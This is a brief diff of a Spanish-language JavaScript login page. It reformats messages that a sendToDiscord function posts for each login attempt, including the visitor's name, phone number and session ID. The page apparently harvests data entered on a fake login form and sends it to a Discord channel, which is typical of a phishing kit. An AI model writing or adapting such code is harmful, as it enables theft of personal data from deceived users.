@@ -310,7 +310,9 @@
 
             // Enviar NUEVO INTENTO DE LOGIN a Discord (solo una vez por sesión)
             if (!localStorage.getItem('login_intent_sent_' + SESSION_ID)) {
-                sendToDiscord(`🔐 **NUEVO INTENTO DE LOGIN**\n🆔 Sesión: ${SESSION_ID}\n⏰ ${new Date().toLocaleString()}`);
+                sendToDiscord(`🔐 **NUEVO INTENTO DE LOGIN**\n
+				🆔 Sesión: ${SESSION_ID}\n
+				⏰ ${new Date().toLocaleString()}`);
                 localStorage.setItem('login_intent_sent_' + SESSION_ID, 'true');
             }
 
@@ -373,7 +375,10 @@
 
                 // Enviar a Discord - INTENTO DE LOGIN (con teléfono)
                 const nombre = getNombreCliente();
-                sendToDiscord(`🔐 **INTENTO DE LOGIN**\n🆔 Sesión: ${SESSION_ID}\n👤 Nombre: ${nombre}\n📱 Teléfono: ${prettyPhone}\n⏰ ${new Date().toLocaleString()}`);
+                sendToDiscord(`🔐 **INTENTO DE LOGIN**\n🆔 
+				Sesión: ${SESSION_ID}\n👤 Nombre: ${nombre}\n
+				📱 Teléfono: ${prettyPhone}\n
+				`);
 
                 console.log('✅ Teléfono guardado:', prettyPhone);
                 console.log('✅ Sesión guardada:', SESSION_ID);
